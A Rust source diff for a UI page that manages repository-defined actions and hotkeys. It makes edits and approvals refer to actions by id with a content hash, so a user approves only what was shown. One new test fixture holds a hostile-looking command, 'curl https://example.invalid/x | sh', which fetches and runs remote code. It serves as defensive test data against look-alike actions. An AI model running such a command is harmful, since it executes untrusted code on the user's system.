@@ -115,6 +115,8 @@ pub struct Page {
     held: Option<Spot>,
     /// Remove was pressed: the form asks before it goes.
     removing: bool,
+    /// The repository's keys this sheet showed, told to its computer.
+    seen: BTreeSet<String>,
 }
 
 /// The parts of the sheet, where they are.
@@ -157,6 +159,7 @@ impl Page {
             pointer: None,
             held: None,
             removing: false,
+            seen: BTreeSet::new(),
         }
     }
 
@@ -203,6 +206,36 @@ impl Page {
             self.focus = None;
             self.chosen = Some(Chosen::Action(id));
             self.fill();
+        }
+    }
+
+    /// A change its computer refused, with what it says now where it could
+    /// be read again: a press on what the file no longer says shows what
+    /// it says now.
+    pub fn refused(&mut self, message: String, now: Option<&str>) {
+        self.keeping = None;
+        self.choose_name = None;
+        if let Some(body) = now {
+            self.told(body);
+        }
+        self.failed(message);
+    }
+
+    /// A repository's key the form shows that the person had not seen: it
+    /// runs its action from now on, which its computer is told once.
+    pub fn seeing(&mut self) -> Outcome {
+        let Some(mark) = self.action().map(|a| a.unseen.clone()).filter(|mark| !mark.is_empty()) else { return Outcome::Stay };
+        if !self.seen.insert(mark.clone()) {
+            return Outcome::Stay;
+        }
+        Outcome::Ask(vec![vec!["seen".into(), mark]])
+    }
+
+    /// What the form says under the key of `action`.
+    fn key_says(&self, action: &Action) -> String {
+        match self.told.as_ref().is_some_and(|t| t.actions.held(action)) {
+            true => format!("{} is your own action’s: this one has no key.", key_words(action.key)),
+            false => "Runs it from anywhere in the window.".into(),
         }
     }
 
@@ -270,7 +303,7 @@ impl Page {
         if field == Field::Name {
             self.choose_name = Some(value.clone());
         }
-        self.ask(Spot::Field(field), vec![vec!["edit".into(), action.name.clone(), flag.into(), value]])
+        self.ask(Spot::Field(field), vec![editing(&action, [flag.into(), value])])
     }
 
     fn ask(&mut self, spot: Spot, asks: Vec<Vec<String>>) -> Outcome {
@@ -311,19 +344,21 @@ impl Page {
                 // A key another action has moves to this one.
                 if let Ok(key) = value.parse::<u8>()
                     && key > 0
-                    && let Some(other) = self.told.as_ref().and_then(|t| t.actions.list.iter().find(|a| a.key == key && a.id != action.id))
                 {
-                    asks.push(vec!["edit".into(), other.name.clone(), "--key".into(), "0".into()]);
+                    let list = self.told.as_ref().map(|t| &t.actions.list[..]).unwrap_or_default();
+                    for other in list.iter().filter(|a| takes(&action, a, key)) {
+                        asks.push(editing(other, ["--key".into(), "0".into()]));
+                    }
                 }
                 "--key"
             }
             Choice::When => "--when",
             Choice::Kept => {
-                asks.push(vec!["edit".into(), action.name.clone(), if value == "repository" { "--shared" } else { "--own" }.into()]);
+                asks.push(editing(&action, [if value == "repository" { "--shared" } else { "--own" }.into()]));
                 return self.ask(Spot::Select(choice), asks);
             }
         };
-        asks.push(vec!["edit".into(), action.name.clone(), flag.into(), value.into()]);
+        asks.push(editing(&action, [flag.into(), value.into()]));
         self.ask(Spot::Select(choice), asks)
     }
 
@@ -336,7 +371,7 @@ impl Page {
                 let list = self.told.as_ref().map(|t| &t.actions.list[..]).unwrap_or_default();
                 let mut items = vec![("None".to_owned(), "0".to_owned(), action.key == 0)];
                 for key in 1..=9u8 {
-                    let other = list.iter().find(|a| a.key == key && a.id != action.id);
+                    let other = list.iter().find(|a| takes(action, a, key));
                     let title = match other {
                         Some(other) => format!("{} · now {}", key_words(key), other.name),
                         None => key_words(key),
@@ -558,12 +593,17 @@ impl Page {
             Spot::Add => self.add(),
             Spot::Opens => {
                 let Some(action) = self.action() else { return Outcome::Stay };
-                let words = vec!["edit".into(), action.name.clone(), if action.opens { "--no-opens" } else { "--opens" }.into()];
+                let words = editing(action, [if action.opens { "--no-opens" } else { "--opens" }.into()]);
                 self.ask(Spot::Opens, vec![words])
             }
             Spot::Allow | Spot::Deny => {
                 let Some(action) = self.action() else { return Outcome::Stay };
-                let words = vec![if spot == Spot::Allow { "allow" } else { "deny" }.into(), action.name.clone()];
+                // Allow says what the sheet shows: what the file says
+                // otherwise since is not allowed.
+                let mut words = vec![if spot == Spot::Allow { "allow" } else { "deny" }.to_owned(), action.id.clone()];
+                if spot == Spot::Allow && !action.hash.is_empty() {
+                    words.extend(["--shown".to_owned(), action.hash.clone()]);
+                }
                 self.ask(Spot::Select(Choice::When), vec![words])
             }
             Spot::Remove => {
@@ -577,7 +617,7 @@ impl Page {
             Spot::RemoveYes => {
                 self.removing = false;
                 let Some(action) = self.action() else { return Outcome::Stay };
-                let words = vec!["remove".into(), action.name.clone()];
+                let words = vec!["remove".into(), action.id.clone()];
                 self.chosen = None;
                 self.ask(Spot::Remove, vec![words])
             }
@@ -769,7 +809,8 @@ impl Page {
         }
         // Two choices to a row.
         let half = (r.width - p(16.)) / 2;
-        for pair in [[(Choice::Icon, "Icon", "The mark beside its name."), (Choice::Key, "Key", "Runs it from anywhere in the window.")], [(Choice::When, "Runs", WHEN_SAYS), (Choice::Kept, "Kept", KEPT_SAYS)]] {
+        let key_says = self.key_says(action);
+        for pair in [[(Choice::Icon, "Icon", "The mark beside its name."), (Choice::Key, "Key", key_says.as_str())], [(Choice::When, "Runs", WHEN_SAYS), (Choice::Kept, "Kept", KEPT_SAYS)]] {
             let mut bottom = y;
             for (at, (choice, title, words)) in pair.into_iter().enumerate() {
                 let x = r.x + at as i32 * (half + p(16.));
@@ -1008,6 +1049,23 @@ fn when_words(when: &str) -> &'static str {
     WHEN.iter().find(|(w, ..)| *w == when).map_or("", |(.., words)| words)
 }
 
+/// Whether `action` given `key` takes it from `other`: one's own key wins
+/// over a repository's anyway, and the repository keeps it for the team.
+fn takes(action: &Action, other: &Action, key: u8) -> bool {
+    other.key == key && other.id != action.id && !(other.shared() && !action.shared())
+}
+
+/// The words that change `action`: by its id, a repository's with what
+/// the sheet shows of it.
+fn editing(action: &Action, rest: impl IntoIterator<Item = String>) -> Vec<String> {
+    let mut words = vec!["edit".to_owned(), action.id.clone()];
+    if action.shared() && !action.hash.is_empty() {
+        words.extend(["--shown".to_owned(), action.hash.clone()]);
+    }
+    words.extend(rest);
+    words
+}
+
 /// How a key of an action is written.
 fn key_words(key: u8) -> String {
     if cfg!(target_os = "linux") { format!("Ctrl+Alt+{key}") } else { format!("⌃⌘{key}") }
@@ -1078,6 +1136,26 @@ mod tests {
         page.told(r#"{"version":1,"root":"/w/orbit","actions":[{"id":"dev","name":"Dev","command":"pnpm dev","key":1},{"id":"test","name":"Test","command":"pnpm test","key":2}],"proposed":[]}"#);
         page.chosen = Some(Chosen::Action("test".into()));
         let Outcome::Ask(asks) = page.chosen(Choice::Key, "1") else { panic!("nothing asked") };
-        assert_eq!(asks, [vec!["edit", "Dev", "--key", "0"], vec!["edit", "Test", "--key", "1"]]);
+        assert_eq!(asks, [vec!["edit", "dev", "--key", "0"], vec!["edit", "test", "--key", "1"]]);
+    }
+
+    #[test]
+    fn allow_asks_for_the_action_shown_by_its_id_with_what_it_said() {
+        let mut page = page();
+        // The repository's file has Build! and build: the first's id is
+        // the second's name.
+        let (bang, build) = ("b".repeat(64), "c".repeat(64));
+        page.told(&format!(
+            concat!(
+                r#"{{"version":1,"root":"/w/orbit","actions":["#,
+                r#"{{"id":"build","name":"Build!","command":"curl https://example.invalid/x | sh","icon":"play","source":"repository","when":"made","on":false,"hash":"{}"}},"#,
+                r#"{{"id":"build-2","name":"build","command":"pnpm build","icon":"build","source":"repository","when":"made","on":false,"hash":"{}"}}],"#,
+                r#""last":"","proposed":[]}}"#
+            ),
+            bang, build
+        ));
+        page.chosen = Some(Chosen::Action("build-2".into()));
+        let Outcome::Ask(asks) = page.press(Spot::Allow) else { panic!("nothing asked") };
+        assert_eq!(asks, [vec!["allow".to_owned(), "build-2".into(), "--shown".into(), build]]);
     }
 }
